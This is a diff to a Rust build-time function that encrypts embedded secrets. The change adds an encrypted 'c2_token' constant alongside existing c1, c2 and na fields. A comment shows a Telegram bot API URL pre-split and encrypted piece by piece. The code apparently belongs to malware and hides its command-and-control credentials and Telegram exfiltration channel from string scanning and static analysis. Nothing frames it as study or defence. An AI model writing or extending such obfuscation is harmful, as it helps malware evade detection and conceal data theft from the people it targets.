@@ -231,6 +231,7 @@ fn encrypt_secrets() {
     let enc_c1 = encrypt_field(get("c1").as_bytes(), "c1");
     let enc_c2 = encrypt_field(get("c2").as_bytes(), "c2");
     let enc_na = encrypt_field(get("na").as_bytes(), "na");
+    let enc_c2_token = encrypt_field(get("c2_token").as_bytes(), "c2_token");
     
     // Telegram URL parts — pre-split and individually encrypted
     let url_parts = ["https://", "api.", "telegram.", "org/", "bot"];
@@ -255,6 +256,7 @@ fn encrypt_secrets() {
 {c1}
 {c2}
 {na}
+{c2_token}
 {url_parts}
 #[allow(dead_code)]
 const URL_PART_COUNT: usize = {url_count};
@@ -264,6 +266,7 @@ const URL_PART_COUNT: usize = {url_count};
         c1 = bytes_to_const("ENC_C1", &enc_c1),
         c2 = bytes_to_const("ENC_C2", &enc_c2),
         na = bytes_to_const("ENC_NA", &enc_na),
+        c2_token = bytes_to_const("ENC_C2_TOKEN", &enc_c2_token),
         url_parts = url_consts.join("\n"),
         url_count = url_parts.len(),
     );
